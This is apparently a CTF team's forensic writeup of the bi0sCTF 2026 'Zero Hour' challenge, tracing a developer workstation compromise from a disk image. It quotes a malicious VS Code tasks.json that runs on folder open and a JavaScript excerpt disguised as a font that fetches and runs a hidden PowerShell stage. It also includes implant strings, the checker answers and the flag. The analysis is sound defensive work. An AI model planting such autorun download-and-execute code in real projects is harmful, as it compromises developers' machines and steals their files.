@@ -1,0 +1,546 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Zero Hour · bi0sCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="A 49 GiB Windows 10 E01. The developer opened a cloned repo whose .vscode/tasks.json ran on folder open, executing a JavaScript file disguised as inter.woff2. That pulled a PowerShell stage which dropped WindowsUpdate.exe (persistence, recon) and then WarFault.exe, a stealer that copied the user's files to C:\Temp and zipped them with 7-Zip. The checker's answers are recovered from the artifacts." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/zero-hour.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Zero Hour · bi0sCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="A 49 GiB Windows 10 E01. The developer opened a cloned repo whose .vscode/tasks.json ran on folder open, executing a JavaScript file disguised as inter.woff2. That pulled a PowerShell stage which dropped WindowsUpdate.exe (persistence, recon) and then WarFault.exe, a stealer that copied the user's files to C:\Temp and zipped them with 7-Zip. The checker's answers are recovered from the artifacts.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/zero-hour.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>Zero Hour</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>Zero Hour</h1>
+        <p class="wu-deck">A VS Code tasks.json autorun to WindowsUpdate.exe and a stealer</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>DFIR</dd></div>
+          <div><dt>Difficulty</dt><dd>Hard for us<span class="meta" title="A 49 GiB E01 with a long intrusion chain (VS Code autorun, a JS font, PowerShell staging, an implant and a stealer) feeding a multi-answer checker; the volume and breadth are the difficulty.">Rated by team</span></dd></div>
+          
+        </dl>
+        <section class="chall" aria-labelledby="chall-h">
+          <h2 class="sech" id="chall-h">The challenge</h2>
+          <div class="chall-desc"><p>A developer&#39;s workstation has been compromised following routine development activity. Examine the provided evidence to uncover exactly what occurred on the system.</p>
+</div>
+          <dl class="chall-facts"><div><dt>Author</dt><dd>m1m1</dd></div><div class="chall-files"><dt>File</dt><dd><ul><li><code>Zero Hour.E01</code><span class="meta">19043.9 MB</span></li></ul></dd></div><div><dt>Instance</dt><dd>Live instance<span class="meta">Offline since the event ended</span></dd></div></dl>
+        </section>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>A 49 GiB Windows 10 E01. The developer opened a cloned repo whose .vscode/tasks.json ran on folder open, executing a JavaScript file disguised as inter.woff2. That pulled a PowerShell stage which dropped WindowsUpdate.exe (persistence, recon) and then WarFault.exe, a stealer that copied the user's files to C:\Temp and zipped them with 7-Zip. The checker's answers are recovered from the artifacts.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route" style="--n:8">
+          <li><a class="stop" href="#evidence" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">Evidence</span></a></li>
+          <li><a class="stop" href="#initial-access-the-repo" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">Initial access: the repo</span></a></li>
+          <li><a class="stop" href="#the-process-chain-security-4688" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">The process chain (Security 4688)</span></a></li>
+          <li><a class="stop" href="#prefetch" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">4</text></svg><span class="lbl">Prefetch</span></a></li>
+          <li><a class="stop" href="#persistence" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">5</text></svg><span class="lbl">Persistence</span></a></li>
+          <li><a class="stop" href="#reversing-the-two-binaries" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">6</text></svg><span class="lbl">Reversing the two binaries</span></a></li>
+          <li><a class="stop" href="#things-that-look-suspicious-but-aren39t" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">7</text></svg><span class="lbl">Things that look suspicious but aren&#39;t</span></a></li>
+          <li><a class="stop" href="#checker" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">8</text></svg><span class="lbl">Checker</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>The handout is a 49 GiB E01 image of a Windows 10 workstation, <code>DESKTOP-DUAAKG6</code>, used by <code>kimsh</code>.
+The developer cloned a GitHub repo and opened it in VS Code. The repo&#39;s <code>.vscode/tasks.json</code>
+had a task set to run on folder open. That task ran a JavaScript file disguised as the font
+<code>inter.woff2</code>. The script pulled a PowerShell stage. The stage dropped an implant,
+<code>WindowsUpdate.exe</code>, which set up persistence, ran recon commands and pulled down a stealer,
+<code>WarFault.exe</code>. WarFault copied the user&#39;s files to <code>C:\Temp</code>, zipped them with 7-Zip and
+deleted itself.</p>
+<p>The flag comes from a netcat checker that asks 14 questions. Most answers come from Security
+event 4688 (process creation, with command lines turned on). Prefetch gives the run times
+and counts. Two answers, the C2 port and the exfil endpoint, are only in the binaries.</p>
+<h2 id="evidence"><a class="wu-anchor" href="#evidence" aria-hidden="true">#</a>Evidence</h2>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">Zero Hour.E01   FTK Imager 4.7.3.81, single segment, deflate
+                logical NTFS volume (no partition table), 103,678,437 sectors
+                stored MD5 9d1d9398d8c8b9c2dbd3117ae40044eb  (ewfverify: SUCCESS)</code></pre>
+      
+    </figure><p>The Sleuth Kit reads the E01 directly, so nothing needs mounting:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">fls -r -m C: <span class="hljs-string">&quot;Zero Hour.E01&quot;</span> &gt; body.txt     <span class="hljs-comment"># full bodyfile</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">icat <span class="hljs-string">&quot;Zero Hour.E01&quot;</span> &lt;inode&gt; &gt; out           <span class="hljs-comment"># pull single files</span></span></span></code></pre>
+      
+    </figure><p>From there I extracted the registry hives, <code>Security.evtx</code>, the PowerShell and Defender
+logs, Edge <code>History</code>, PSReadLine history, the prefetch files and the malware. The host
+time zone is <strong>India Standard Time (UTC+5:30)</strong>, from
+<code>SYSTEM\ControlSet001\Control\TimeZoneInformation</code>. All the times below are UTC, which is
+what the checker wants.</p>
+<h2 id="initial-access-the-repo"><a class="wu-anchor" href="#initial-access-the-repo" aria-hidden="true">#</a>Initial access: the repo</h2>
+<p>PSReadLine history (<code>ConsoleHost_history.txt</code>) is short:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">powershell</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-powershell">cd .\Documents\Projects\
+git clone https://github.com/y0r111/atlas.git</code></pre>
+      
+    </figure><p><code>atlas/.git/logs/HEAD</code> puts the clone at 13:02:32. Edge <code>History</code> shows the user visiting
+<code>github.com/y0r111/atlas</code> a minute earlier. Inside the repo, <code>.vscode/tasks.json</code>:</p>
+<figure class="wu-code" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">json</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-json"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-punctuation">{</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  <span class="hljs-attr">&quot;label&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;Build&quot;</span><span class="hljs-punctuation">,</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  <span class="hljs-attr">&quot;type&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;shell&quot;</span><span class="hljs-punctuation">,</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  <span class="hljs-attr">&quot;command&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;node&quot;</span><span class="hljs-punctuation">,</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">  <span class="hljs-attr">&quot;args&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">[</span><span class="hljs-string">&quot;${workspaceFolder}/assets/fonts/inter.woff2&quot;</span><span class="hljs-punctuation">]</span><span class="hljs-punctuation">,</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">  <span class="hljs-attr">&quot;runOptions&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-punctuation">{</span> <span class="hljs-attr">&quot;runOn&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;folderOpen&quot;</span> <span class="hljs-punctuation">}</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-punctuation">}</span></span></span></code></pre>
+      
+    </figure><p><code>runOn: folderOpen</code> runs the task as soon as the folder is opened in VS Code. A real
+<code>inter.woff2</code> is a binary font. This one is 1,279 bytes of JavaScript:</p>
+<figure class="wu-code" data-lines="9">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">const</span> url = <span class="hljs-string">&quot;http://172.31.57.172:8000/Serv1ce.ps1&quot;</span>;</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">const</span> destination = path.<span class="hljs-title function_">join</span>(os.<span class="hljs-title function_">tmpdir</span>(), <span class="hljs-string">&quot;Serv1ce.ps1&quot;</span>);</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">http.<span class="hljs-title function_">get</span>(url, <span class="hljs-function">(<span class="hljs-params">response</span>) =&gt;</span> {</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    ...</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    <span class="hljs-title function_">execFile</span>(<span class="hljs-string">&quot;powershell.exe&quot;</span>,</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">        [<span class="hljs-string">&quot;-NoProfile&quot;</span>, <span class="hljs-string">&quot;-ExecutionPolicy&quot;</span>, <span class="hljs-string">&quot;Bypass&quot;</span>, <span class="hljs-string">&quot;-WindowStyle&quot;</span>, <span class="hljs-string">&quot;Hidden&quot;</span>, <span class="hljs-string">&quot;-File&quot;</span>, destination],</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">        { <span class="hljs-attr">timeout</span>: <span class="hljs-number">20000</span>, <span class="hljs-attr">windowsHide</span>: <span class="hljs-literal">true</span> },</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">        <span class="hljs-function">() =&gt;</span> <span class="hljs-built_in">setTimeout</span>(<span class="hljs-function">() =&gt;</span> fs.<span class="hljs-title function_">unlinkSync</span>(destination), <span class="hljs-number">3000</span>));</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">});</span></span></code></pre>
+      
+    </figure><p>It downloads <code>Serv1ce.ps1</code> (note the <code>1</code>), runs it hidden and deletes it 3 seconds later.</p>
+<p>The checker wants <code>inter.woff2</code> as the artifact that &quot;initiated the compromise&quot;.
+<code>tasks.json</code> is only the trigger, and the checker rejected it.</p>
+<h2 id="the-process-chain-security-4688"><a class="wu-anchor" href="#the-process-chain-security-4688" aria-hidden="true">#</a>The process chain (Security 4688)</h2>
+<p>Command-line auditing was on, so Security.evtx records the whole chain with parent PIDs:</p>
+<table>
+<thead>
+<tr>
+<th>UTC</th>
+<th>Process (pid)</th>
+<th>Parent</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>13:18:46</td>
+<td><code>powershell.exe -Command node C:\Users\kimsh\Documents\Projects\atlas/assets/fonts/inter.woff2</code> (0x2580)</td>
+<td><code>Code.exe</code> 0x1990 (VS Code&#39;s terminal host)</td>
+</tr>
+<tr>
+<td>13:19:49</td>
+<td><code>node.exe ...\inter.woff2</code> (0xd94)</td>
+<td>powershell 0x2580</td>
+</tr>
+<tr>
+<td>13:19:58</td>
+<td><code>powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File C:\Users\kimsh\AppData\Local\Temp\Serv1ce.ps1</code> (0x4c4)</td>
+<td>node</td>
+</tr>
+<tr>
+<td>13:20:17</td>
+<td><code>C:\Users\kimsh\AppData\Local\Temp\WindowsUpdate.exe /quiet</code> (0x135c)</td>
+<td>powershell 0x4c4</td>
+</tr>
+<tr>
+<td>13:20:29</td>
+<td><code>cmd.exe /c &quot;whoami&quot; &gt; c:\temp\cmd_out.txt 2&gt;&amp;1</code></td>
+<td>WindowsUpdate</td>
+</tr>
+<tr>
+<td>13:20:35</td>
+<td><code>cmd.exe /c &quot;ipconfig&quot; &gt; c:\temp\cmd_out.txt 2&gt;&amp;1</code></td>
+<td>WindowsUpdate</td>
+</tr>
+<tr>
+<td>13:20:37</td>
+<td><code>cmd.exe /c &quot;dir&quot; &gt; ...</code> (again at 13:21:15 and 13:21:18)</td>
+<td>WindowsUpdate</td>
+</tr>
+<tr>
+<td>13:20:54</td>
+<td><code>C:\Users\kimsh\AppData\Local\Temp\WarFault.exe</code> (0x23a0)</td>
+<td>WindowsUpdate</td>
+</tr>
+<tr>
+<td>13:21:40</td>
+<td><code>cmd /c powershell -command &quot;&amp; &#39;C:\Program Files\7-Zip\7z.exe&#39; a &#39;C:\Temp\data.zip&#39; &#39;C:\Temp\browser_data&#39;&quot;</code></td>
+<td>WarFault</td>
+</tr>
+<tr>
+<td>13:21:44</td>
+<td><code>cmd.exe /c &quot;netstat&quot; &gt; c:\temp\cmd_out.txt 2&gt;&amp;1</code></td>
+<td>WindowsUpdate</td>
+</tr>
+<tr>
+<td>13:21:45</td>
+<td><code>7z.exe a C:\Temp\data.zip C:\Temp\browser_data</code></td>
+<td>powershell</td>
+</tr>
+<tr>
+<td>13:26:03</td>
+<td><code>powershell -WindowStyle Hidden -Command &quot;Start-Sleep -Seconds 2; Remove-Item -LiteralPath &#39;...\Temp\WarFault.exe&#39; -Force&quot;</code></td>
+<td>WarFault</td>
+</tr>
+<tr>
+<td>13:52:37</td>
+<td><code>...\Temp\WindowsUpdate.exe</code></td>
+<td><code>explorer.exe</code> (Run key, after a reboot)</td>
+</tr>
+<tr>
+<td>13:52:40</td>
+<td><code>...\Startup\WindowsUpdate.exe</code></td>
+<td><code>explorer.exe</code> (Startup folder)</td>
+</tr>
+</tbody></table>
+<p>Copilot was running inside VS Code (<code>copilot-runtime.exe</code>, started at 13:15:27). It&#39;s a
+red herring. Nothing in the chain descends from it. The parent, pid 0x1990, is the same
+Code.exe that spawned the integrated-terminal shells, and that&#39;s the process that runs
+tasks. VS Code read <code>tasks.json</code> at 13:18:42, four seconds before the PowerShell started.</p>
+<h2 id="prefetch"><a class="wu-anchor" href="#prefetch" aria-hidden="true">#</a>Prefetch</h2>
+<p>No prefetch parser was installed, so I wrote a small LZXPRESS-Huffman (MAM) decoder
+(<code>work/pfparse.py</code>). The run counts match the 4688 events:</p>
+<table>
+<thead>
+<tr>
+<th>Prefetch</th>
+<th>Runs</th>
+<th>Last run times (UTC)</th>
+<th>Notes</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>WINDOWSUPDATE.EXE-C210D63B.pf</code></td>
+<td>2</td>
+<td>13:20:17, 13:52:37</td>
+<td>refs the <code>%TEMP%</code> and Startup paths, plus <code>%TEMP%\LIBCRYPTO-4-X64.DLL</code></td>
+</tr>
+<tr>
+<td><code>WARFAULT.EXE-4C9A2E13.pf</code></td>
+<td>1</td>
+<td>13:20:54</td>
+<td></td>
+</tr>
+<tr>
+<td><code>7Z.EXE-E3EC114E.pf</code></td>
+<td>1</td>
+<td>13:21:45</td>
+<td>lists everything staged under <code>\TEMP\BROWSER_DATA\</code></td>
+</tr>
+</tbody></table>
+<p>The 7z prefetch lists the files that were stolen. Despite the folder name there were no
+browser databases (Chrome isn&#39;t installed). WarFault copied Desktop, Documents and
+Downloads: <code>credentials_old.txt</code>, <code>token.txt</code>, <code>backup_november.zip</code>, <code>Q4_roadmap.csv</code>,
+<code>VPN_setup.pdf</code> and all seven project folders.</p>
+<h2 id="persistence"><a class="wu-anchor" href="#persistence" aria-hidden="true">#</a>Persistence</h2>
+<p><code>WindowsUpdate.exe</code> installs itself two ways:</p>
+<ul>
+<li><code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code> value <code>WindowsUpdate</code> =
+<code>C:\Users\kimsh\AppData\Local\Temp\WindowsUpdate.exe</code></li>
+<li>a byte-identical copy at
+<code>C:\Users\kimsh\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\WindowsUpdate.exe</code></li>
+</ul>
+<p>The MFT shows the Startup copy created at <strong>13:20:17</strong>, the same second the implant
+started. That&#39;s the &quot;persistence first established&quot; time. The Run key&#39;s LastWrite is
+14:07:25, which is later, so don&#39;t use it. The machine rebooted at about 13:50, and both
+entries fired at logon (13:52:37 and 13:52:40), which proves the persistence works.</p>
+<h2 id="reversing-the-two-binaries"><a class="wu-anchor" href="#reversing-the-two-binaries" aria-hidden="true">#</a>Reversing the two binaries</h2>
+<p>The C2 port and the exfil endpoint aren&#39;t in any log. Both are in the binaries.</p>
+<p><code>WindowsUpdate.exe</code> (86,408 B, MD5 <code>231bf0675b14cc3c4257fe3d324bbac4</code>, PE32+, MinGW,
+OpenSSL):</p>
+<figure class="wu-code wu-code-output" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">$ strings -a WindowsUpdate.exe
+BytJrBVgxE90Qv40ifSnuO0OjIwU1kCA        &lt;- 32 chars = AES-256 key (EVP_aes_256_cbc imported)
+172.31.57.172
+http://172.31.57.172:8000/WarFault.exe
+connect_to_c2
+c:\temp\rat.log
+cmd.exe /c &quot;%s&quot; &gt; c:\temp\cmd_out.txt 2&gt;&amp;1</code></pre>
+      
+    </figure><p>The port is not a string. It&#39;s the constant passed to <code>htons</code> in <code>connect_to_c2</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">1400018db:  mov  $0x1f90,%ecx        ; 0x1f90 = 8080
+1400018e0:  call *__imp_htons</code></pre>
+      
+    </figure><p>So the C2 is <strong>172.31.57.172:8080</strong>. Port 8000 on the same host is only the HTTP server
+that serves the payloads.</p>
+<p><code>WarFault.exe</code> (92,619 B, MD5 <code>885d408bbfb90534fe42dbfbe2593adb</code>) deleted itself from
+<code>%TEMP%</code>, but the HTTP download left a copy in the IE cache:
+<code>INetCache\IE\40I7461Y\WarFault[1].exe</code>. It reads the same way:</p>
+<figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-text">$ strings -a WarFault.exe | grep -E '[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+'
+192.168.1.42
+$ objdump -d WarFault.exe | grep -B30 '&lt;__imp_htons&gt;' | grep '\$0x'
+140001824:  mov  $0x152a,%ecx        ; 0x152a = 5418</code></pre>
+      
+    </figure><p>The exfil destination is <strong>192.168.1.42:5418</strong>.</p>
+<h2 id="things-that-look-suspicious-but-aren39t"><a class="wu-anchor" href="#things-that-look-suspicious-but-aren39t" aria-hidden="true">#</a>Things that look suspicious but aren&#39;t</h2>
+<ul>
+<li><strong>The FTK/Exterro PowerShell</strong> (<code>Clear-WindowsDefenderExcl.txt</code>,
+<code>Get-MpPreference</code>/<code>Remove-MpPreference</code>). This is the acquisition tool cleaning up its own
+Defender exclusions. It&#39;s not the attacker tampering with Defender.</li>
+<li><strong>RUXIM / PLUGScheduler</strong> (a scheduled task installed by msiexec at 14:10–14:18). It&#39;s
+the legitimate Windows update helper.</li>
+<li><strong>The USN journal.</strong> It only covers 13:58–16:57, so it starts after the attack and has
+no records for any of the attacker&#39;s files.</li>
+<li><strong>Carving.</strong> <code>Serv1ce.ps1</code>, <code>data.zip</code>, <code>cmd_out.txt</code> and all of <code>C:\Temp</code> are gone. A
+full pass over the 18 GiB of unallocated space found nothing. None of the questions need
+them.</li>
+</ul>
+<h2 id="checker"><a class="wu-anchor" href="#checker" aria-hidden="true">#</a>Checker</h2>
+<p>Run <code>nc 3.111.13.29 &lt;port&gt;</code> and pick menu option <strong>2</strong> (option 1 is The Assailant). Each
+question comes after a <code>a % b = ?</code> proof-of-work. A wrong answer only sends you back to the
+menu, so I replayed the known answers with <code>work/step.py</code> and stopped at each new question.</p>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>Question</th>
+<th>Answer</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>Filename of the artifact that initiated the compromise</td>
+<td><code>inter.woff2</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>URL <code>inter.woff2</code> uses for the next stage</td>
+<td><code>http://172.31.57.172:8000/Serv1ce.ps1</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>Primary malicious executable</td>
+<td><code>WindowsUpdate.exe</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>When it first ran (UTC)</td>
+<td><code>04-12-2026 13:20:17</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>When persistence was first set up, and the user</td>
+<td><code>04-12-2026 13:20:17_kimsh</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>Primary C2 ip:port</td>
+<td><code>172.31.57.172:8080</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>C2 encryption key</td>
+<td><code>BytJrBVgxE90Qv40ifSnuO0OjIwU1kCA</code></td>
+</tr>
+<tr>
+<td>8</td>
+<td>Commands run, in order</td>
+<td><code>whoami,ipconfig,dir,netstat</code></td>
+</tr>
+<tr>
+<td>9</td>
+<td>Recon output file</td>
+<td><code>C:\Temp\cmd_out.txt</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>When the secondary executable first ran (UTC)</td>
+<td><code>04-12-2026 13:20:54</code></td>
+</tr>
+<tr>
+<td>11</td>
+<td>Path of the data-collection executable</td>
+<td><code>C:\Users\kimsh\AppData\Local\Temp\WarFault.exe</code></td>
+</tr>
+<tr>
+<td>12</td>
+<td>File prepared for exfiltration</td>
+<td><code>C:\Temp\data.zip</code></td>
+</tr>
+<tr>
+<td>13</td>
+<td>Exfiltration ip:port</td>
+<td><code>192.168.1.42:5418</code></td>
+</tr>
+<tr>
+<td>14</td>
+<td>Unique malicious executables run</td>
+<td><code>2</code></td>
+</tr>
+</tbody></table>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-text">All answers are correct!
+Flag: bi0sctf{…}</code></pre>
+      
+    </figure><h2 id="takeaways"><a class="wu-anchor" href="#takeaways" aria-hidden="true">#</a>Takeaways</h2>
+<ul>
+<li>With 4688 command-line auditing turned on, Security.evtx gives you the whole chain. Start
+there before any carving.</li>
+<li>Ports often aren&#39;t strings. Find the constant loaded before the <code>htons</code> call.</li>
+<li>Check which process is really the parent before you blame something. Copilot was there,
+but it wasn&#39;t the attack path.</li>
+<li>For &quot;first established&quot; questions, use the MFT creation time. A registry LastWrite is
+only the last time the key changed.</li>
+</ul>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>bi0sctf{1nv3st1gat110n_r3v3al3d_th3_truth_gg5_829471}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">bi0sctf{1nv3st1gat110n_r3v3al3d_th3_truth_gg5_829471}</code></details>
